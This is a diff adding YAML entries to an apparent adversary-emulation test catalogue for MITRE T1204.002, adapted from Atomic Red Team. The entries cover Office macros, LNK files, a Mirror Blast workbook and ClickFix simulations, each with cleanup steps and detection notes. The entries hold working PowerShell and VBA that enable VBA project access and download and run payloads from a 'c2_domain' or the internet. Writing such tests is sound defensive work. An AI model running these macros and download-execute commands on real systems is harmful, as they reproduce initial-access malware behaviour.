+            $comp.CodeModule.AddFromString($Code)
+            $app.Run($Sub)
+            $doc.Close(0)
+          } finally {
+            $app.Quit()
+            Remove-ItemProperty -Path $key -Name AccessVBOM -ErrorAction SilentlyContinue
+            [void][Runtime.InteropServices.Marshal]::ReleaseComObject($app)
+          }
+        }
+        $code = (Get-Content -Raw "#{tool:art-t1204-chromeexec-macro}").Replace("/atomic-red-team/master/", "/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/")
+        $start = Get-Date
+        Invoke-SimTestMacro -Product "Word" -Code $code -Sub "ExecChrome" -NoWrap
+        $ev = Get-CimInstance Win32_Process -Filter "Name='mshta.exe'" | Where-Object { $_.CommandLine -match "x86Host" }
+        if (-not $ev) { Write-Error "the macro did not reach its mshta stage"; exit 1 }
+        exit 0
+    success_criteria: The macro runs Chrome headless and evaluates the payload in an x86 mshta host.
+    cleanup:
+      shell: powershell
+      command: |
+        $before = @(Get-Content "$env:TEMP\simtest-T1204-mshta-before.txt" -ErrorAction SilentlyContinue)
+        Get-Process -Name mshta -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1204-calc-before.txt" -ErrorAction SilentlyContinue)
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1204-mshta-before.txt", "$env:TEMP\simtest-T1204-calc-before.txt" -Force -ErrorAction SilentlyContinue
+      verify: |
+        $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+            (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+        if ($on) { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: 'Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). chrome.exe
+        --headless --dump-dom started by WINWORD.EXE; SysWOW64 mshta.exe about: with an HTA object.'
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: 259d02d3-6a58-4b9f-9070-db4eac55e222
+    name: AMTSO potentially unwanted application test file downloaded and run
+    description: Downloads the AMTSO test file that security products are meant to flag as a potentially unwanted
+      application, then runs it. Protection should stop it.
+    source:
+      type: art
+      art_guid: 02f35d62-9fdc-4a97-b899-a5d9a876d295
+      art_name: Potentially Unwanted Applications (PUA)
+      changes: Only the process the test started is stopped (ART stops every process of that name); success checks
+        it was downloaded and started, and a quarantine or block shows up as PREVENTED; cleanup removes the file and
+        is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      pua_url:
+        description: AMTSO PUA test file.
+        type: string
+        default: http://amtso.eicar.org/PotentiallyUnwanted.exe
+    execute:
+      shell: powershell
+      command: |
+        Invoke-WebRequest "#{pua_url}" -OutFile "$env:TEMP\simtest-PotentiallyUnwanted.exe" -UseBasicParsing
+        if (-not (Test-Path "$env:TEMP\simtest-PotentiallyUnwanted.exe")) { exit 1 }
+        $p = Start-Process -FilePath "$env:TEMP\simtest-PotentiallyUnwanted.exe" -PassThru
+        Set-Content "$env:TEMP\simtest-pua.pid" $p.Id
+        exit 0
+    success_criteria: The PUA test file is downloaded and starts (or is blocked by protection).
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-pua.pid") { Stop-Process -Id ([int](Get-Content "$env:TEMP\simtest-pua.pid")) -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-PotentiallyUnwanted.exe", "$env:TEMP\simtest-pua.pid" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-PotentiallyUnwanted.exe") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Defender or EDR PUA detections (Windows Defender/Operational 1116/1117) for the AMTSO file.
+      false_positives: None; the file exists only for testing.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: 83d3a602-9434-4630-86aa-caaedc260711
+    name: Macro downloads a payload from a lab web server with PowerShell
+    description: Runs an Office macro that starts PowerShell to download a file from a web server you choose to the
+      Desktop, the most common maldoc first stage.
+    source:
+      type: art
+      art_guid: 5202ee05-c420-4148-bf5e-fd7f7d24850c
+      art_name: Office Generic Payload Download
+      changes: ART's Invoke-MalDoc.ps1 is inlined, so nothing is downloaded; VBA project access (AccessVBOM) is always
+        turned off again, even on errors, and the test is skipped if it is already on, so a user's setting is never
+        removed (Invoke-MalDoc deletes it either way); the macro text is inlined; c2_domain has no default and the
+        test is skipped until you set it to a lab web server; file_name defaults to a plain file name (ART's default
+        is a full URL, which makes the macro build an invalid path); skipped if the file already exists on the Desktop;
+        success checks the file arrived; cleanup removes it and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internal
+    input_arguments:
+      ms_product:
+        description: Office application to use, Word or Excel.
+        type: string
+        default: Word
+      c2_domain:
+        description: Lab web server, for example http://10.0.0.5. Required.
+        type: string
+        default: ''
+      c2_parent_directory:
+        description: Folder on the server.
+        type: string
+        default: ''
+      file_name:
+        description: File to download.
+        type: string
+        default: test9-example-payload.txt
+    dependencies:
+      - check: try { $app = New-Object -ComObject "#{ms_product}.Application"; $app.Quit(); exit 0 } catch { exit
+          1 }
+        shell: powershell
+        description: Microsoft Office (#{ms_product}) is installed
+      - check: |
+          $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+              (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+          if ($on) { exit 1 } else { exit 0 }
+        shell: powershell
+        description: Trust access to the VBA project object model (AccessVBOM) is not already enabled
+      - check: if ("#{c2_domain}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: c2_domain is set to a lab web server
+      - check: if (Test-Path "$env:USERPROFILE\Desktop\#{file_name}") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: The file does not already exist on the Desktop
+    execute:
+      shell: powershell
+      command: |
+        function Invoke-SimTestMacro([string]$Product, [string]$Code, [string]$Sub = "Test", [switch]$NoWrap) {
+          $app = New-Object -ComObject "$Product.Application"
+          $key = "HKCU:\Software\Microsoft\Office\$($app.Version)\$Product\Security"
+          if (-not (Test-Path $key)) { New-Item -Path $key -Force | Out-Null }
+          Set-ItemProperty -Path $key -Name AccessVBOM -Value 1
+          try {
+            if (-not $NoWrap) { $Code = "Sub $Sub()`n$Code`nEnd Sub" }
+            if ($Product -eq "Word") { $doc = $app.Documents.Add() } else { $doc = $app.Workbooks.Add() }
+            $comp = $doc.VBProject.VBComponents.Add(1)
+            $comp.CodeModule.AddFromString($Code)
+            $app.Run($Sub)
+            $doc.Close(0)
+          } finally {
+            $app.Quit()
+            Remove-ItemProperty -Path $key -Name AccessVBOM -ErrorAction SilentlyContinue
+            [void][Runtime.InteropServices.Marshal]::ReleaseComObject($app)
+          }
+        }
+        $code = "Dim pscmd As String`npscmd = `"Powershell Invoke-WebRequest -OutFile C:\Users\$env:username\Desktop\#{file_name} '#{c2_domain}/#{c2_parent_directory}/#{file_name}'`"`nSet WshShell = CreateObject(`"WScript.Shell`")`nSet WshShellExec = WshShell.Exec(pscmd)"
+        Invoke-SimTestMacro -Product "#{ms_product}" -Code $code
+        for ($i = 0; $i -lt 30 -and -not (Test-Path "$env:USERPROFILE\Desktop\#{file_name}"); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Test-Path "$env:USERPROFILE\Desktop\#{file_name}")) { Write-Error "the payload did not arrive"; exit 1 }
+        exit 0
+    success_criteria: The macro's PowerShell downloads the file to the Desktop.
+    cleanup:
+      shell: powershell
+      command: |
+        Remove-Item "$env:USERPROFILE\Desktop\#{file_name}" -Force -ErrorAction SilentlyContinue
+      verify: |-
+        $on = Get-ChildItem "HKCU:\Software\Microsoft\Office" -ErrorAction SilentlyContinue | Where-Object {
+            (Get-ItemProperty -Path "$($_.PSPath)\#{ms_product}\Security" -Name AccessVBOM -ErrorAction SilentlyContinue).AccessVBOM -eq 1 }
+        if ($on) { exit 1 }
+        if (Test-Path "$env:USERPROFILE\Desktop\#{file_name}") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). powershell.exe
+        Invoke-WebRequest started by an Office application.
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: df7a6f52-ed52-4651-b0e7-2127c21725b3
+    name: Shortcut file downloads and starts a program with PowerShell
+    description: Opens ART's test10.lnk, a shortcut whose target is PowerShell downloading the latest PuTTY to TEMP
+      as a.exe and starting it, as LNK-based phishing does.
+    source:
+      type: art
+      art_guid: 581d7521-9c4b-420e-9695-2aec5241167f
+      art_name: LNK Payload Download
+      changes: The shortcut comes from the hash-pinned manifest (ART downloads it from master at run time); PuTTY
+        instances running before are recorded and only new a.exe processes are stopped; skipped if TEMP\a.exe already
+        exists, so cleanup never removes someone else's file; success checks the program was downloaded; cleanup removes
+        the shortcut copy and a.exe and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: art-t1204-test10-lnk
+      - check: if (Test-Path "$env:TEMP\a.exe") { exit 1 } else { exit 0 }
+        shell: powershell
+        description: TEMP\a.exe does not already exist
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1204-lnk" | Out-Null
+        Copy-Item "#{tool:art-t1204-test10-lnk}" "$env:TEMP\simtest-T1204-lnk\test10.lnk" -Force
+        Start-Process "$env:TEMP\simtest-T1204-lnk\test10.lnk"
+        for ($i = 0; $i -lt 30 -and -not (Test-Path "$env:TEMP\a.exe"); $i++) { Start-Sleep -Seconds 1 }
+        Start-Sleep -Seconds 3
+        if (-not (Test-Path "$env:TEMP\a.exe")) { Write-Error "the shortcut did not download its payload"; exit 1 }
+        exit 0
+    success_criteria: The shortcut's PowerShell downloads a.exe to TEMP and starts it.
+    cleanup:
+      shell: powershell
+      command: |
+        Get-Process -Name a -ErrorAction SilentlyContinue | Where-Object { $_.Path -eq "$env:TEMP\a.exe" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\a.exe" -Force -ErrorAction SilentlyContinue
+        Remove-Item "$env:TEMP\simtest-T1204-lnk" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if ((Test-Path "$env:TEMP\a.exe") -or (Test-Path "$env:TEMP\simtest-T1204-lnk")) { exit 1 } else { exit
+        0 }
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). explorer.exe
+        opening a .lnk whose target is powershell.exe with a download command (Sysmon 1).
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: f8e2f35d-bb39-4f09-ada1-64cee6eccbb6
+    name: Workbook macro installs an MSI from the internet (Mirror Blast)
+    description: Allows all macros in Excel (VBAWarnings=1), then opens ART's workbook whose Auto_Open macro runs
+      obfuscated JScript that installs the 7-Zip 21.07 MSI straight from 7-zip.org through WindowsInstaller.Installer,
+      as the Mirror Blast campaign did.
+    source:
+      type: art
+      art_guid: 24fd9719-7419-42dd-bce6-ab3463110b3c
+      art_name: Mirror Blast Emulation
+      changes: The workbook comes from the hash-pinned manifest; Excel is started from its App Paths entry (ART uses
+        an 'Excel 2016.lnk' shortcut that current Office does not create); VBAWarnings is saved and restored by the
+        runner (ART deletes it); skipped if 7-Zip is already installed, so cleanup never removes a real installation;
+        Excel windows open before are left alone and only the one the test opened is closed; success checks 7-Zip
+        was installed; cleanup uninstalls it and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    dependencies:
+      - tool: art-t1204-mirrorblast-xlsm
+      - check: try { $app = New-Object -ComObject "Excel.Application"; $app.Quit(); exit 0 } catch { exit 1 }
+        shell: powershell
+        description: Microsoft Office (Excel) is installed
+      - check: if ((Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*', 'HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*'
+          -ErrorAction SilentlyContinue | Where-Object { $_.DisplayName -like '7-Zip*' })) { exit 1 } else { exit
+          0 }
+        shell: powershell
+        description: 7-Zip is not already installed
+    registry:
+      - key: HKCU\SOFTWARE\Microsoft\Office\16.0\Excel\Security
+        value: VBAWarnings
+    execute:
+      shell: powershell
+      command: |
+        New-ItemProperty -Path Registry::HKEY_CURRENT_USER\SOFTWARE\Microsoft\Office\16.0\Excel\Security -Name "VBAWarnings" -Value "1" -PropertyType DWORD -Force | Out-Null
+        Get-Process -Name EXCEL -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1204-excel-before.txt"
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1204-mirrorblast" | Out-Null
+        Copy-Item "#{tool:art-t1204-mirrorblast-xlsm}" "$env:TEMP\simtest-T1204-mirrorblast\mirrorblast_emulation.xlsm" -Force
+        $excel = (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\excel.exe').'(Default)'
+        Start-Process -FilePath $excel -ArgumentList "`"$env:TEMP\simtest-T1204-mirrorblast\mirrorblast_emulation.xlsm`""
+        for ($i = 0; $i -lt 180 -and -not (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*', 'HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*' -ErrorAction SilentlyContinue | Where-Object { $_.DisplayName -like '7-Zip*' }); $i++) { Start-Sleep -Seconds 1 }
+        if (-not (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*', 'HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*' -ErrorAction SilentlyContinue | Where-Object { $_.DisplayName -like '7-Zip*' })) { Write-Error "7-Zip was not installed"; exit 1 }
+        exit 0
+      timeout_seconds: 600
+    success_criteria: The workbook's macro installs 7-Zip from 7-zip.org.
+    cleanup:
+      shell: powershell
+      command: |
+        $before = @(Get-Content "$env:TEMP\simtest-T1204-excel-before.txt" -ErrorAction SilentlyContinue)
+        Get-Process -Name EXCEL -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id } | Stop-Process -Force -ErrorAction SilentlyContinue
+        $z = (Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*', 'HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*' -ErrorAction SilentlyContinue | Where-Object { $_.DisplayName -like '7-Zip*' })
+        foreach ($p in @($z)) { if ($p.PSChildName -match "^{") { Start-Process msiexec.exe -ArgumentList "/x", $p.PSChildName, "/qn", "/norestart" -Wait } }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-T1204-mirrorblast", "$env:TEMP\simtest-T1204-excel-before.txt" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if ((Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\*', 'HKLM:\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\*' -ErrorAction SilentlyContinue | Where-Object { $_.DisplayName -like '7-Zip*' })) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1204-mirrorblast") { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: Office applications (WINWORD.EXE, EXCEL.EXE) starting cmd, powershell, wscript, cscript, mshta or explorer
+        (Sysmon 1, Security 4688); Office writing scripts or executables (Sysmon 11); script hosts and LNK files downloading
+        and starting programs; ASR rule events (Microsoft-Windows-Windows Defender/Operational 1121/1122). EXCEL.EXE
+        loading ScriptControl (jscript.dll) and msiexec installing from an internet URL (MsiInstaller 1033/11707).
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: b099c7f0-e3a3-4f1d-a039-376dc254c5a4
+    name: Run dialog history (RunMRU) entry for mshta written (ClickFix)
+    description: Writes an mshta command into the Run dialog history (RunMRU), the trace a ClickFix lure leaves when
+      a user is tricked into pasting a command into Win+R.
+    source:
+      type: art
+      art_guid: 3f3120f0-7e50-4be2-88ae-54c61230cb9f
+      art_name: ClickFix Campaign - Abuse RunMRU to Launch mshta via PowerShell
+      changes: The value is saved and restored by the runner, including removing it if it did not exist; success checks
+        the value was written.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      hta_url:
+        description: Address written after mshta in the entry; nothing is fetched.
+        type: string
+        default: http://localhost/hello6.hta
+    registry:
+      - key: HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
+        value: atomictest
+    execute:
+      shell: powershell
+      command: |
+        Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU" -Name "atomictest" -Value '"C:\Windows\System32\mshta.exe" #{hta_url}'
+        if (-not (Get-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU" -Name atomictest -ErrorAction SilentlyContinue)) { exit 1 }
+        exit 0
+    success_criteria: RunMRU holds the atomictest entry with the mshta command.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved registry values"
+    analyst_notes:
+      triage: RunMRU values containing mshta, powershell, curl or cmd with URLs (registry telemetry, Sysmon 13); forensic
+        triage of RunMRU after a suspected ClickFix lure.
+      false_positives: Users run commands from Win+R every day; URLs and script hosts there are the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
+
+  - id: a0ff5162-6000-4f41-bfac-695ed927ad03
+    name: Batch file downloaded and run (ClickFix lure)
+    description: Downloads a harmless batch file that pretends to fix the computer and runs it in a visible window,
+      the second stage of a ClickFix lure.
+    source:
+      type: art
+      art_guid: 22386853-f68d-4b50-a362-de235127c443
+      art_name: Simulate Click-Fix via Downloaded BAT File
+      changes: The URL is pinned to ART commit a0e3f9b (ART uses master); the batch file's window is closed by its
+        process ID in cleanup (ART's cleanup assigns to PowerShell's read-only $pid variable, so it fails and leaves
+        the window open); success checks the batch file started; cleanup removes the file and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      url:
+        description: Batch file to download.
+        type: string
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1204.002/src/click-fix.bat
+    execute:
+      shell: powershell
+      command: |
+        Invoke-WebRequest -Uri "#{url}" -OutFile "$env:TEMP\simtest-click-fix.bat" -UseBasicParsing
+        if (-not (Test-Path "$env:TEMP\simtest-click-fix.bat")) { exit 1 }
+        $p = Start-Process -FilePath "$env:TEMP\simtest-click-fix.bat" -PassThru -WindowStyle Normal
+        Set-Content "$env:TEMP\simtest-click-fix.pid" $p.Id
+        if (-not $p.Id) { exit 1 }
+        exit 0
+    success_criteria: The downloaded batch file runs in its own window.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-click-fix.pid") { $id = [int](Get-Content "$env:TEMP\simtest-click-fix.pid")
+          Get-CimInstance Win32_Process -Filter "ParentProcessId=$id" | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+          Stop-Process -Id $id -Force -ErrorAction SilentlyContinue }
+        Start-Sleep -Seconds 1
+        Remove-Item "$env:TEMP\simtest-click-fix.bat", "$env:TEMP\simtest-click-fix.pid" -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-click-fix.bat") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: PowerShell downloading a .bat and starting it; cmd.exe running a batch file from TEMP shortly after
+        a browser or Run-dialog launch.
+      false_positives: Legitimate macros in business workbooks start helper programs occasionally; build an allow
+        list of known documents and paths.
+    references:
+      - https://attack.mitre.org/techniques/T1204/002/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.002/T1204.002.yaml
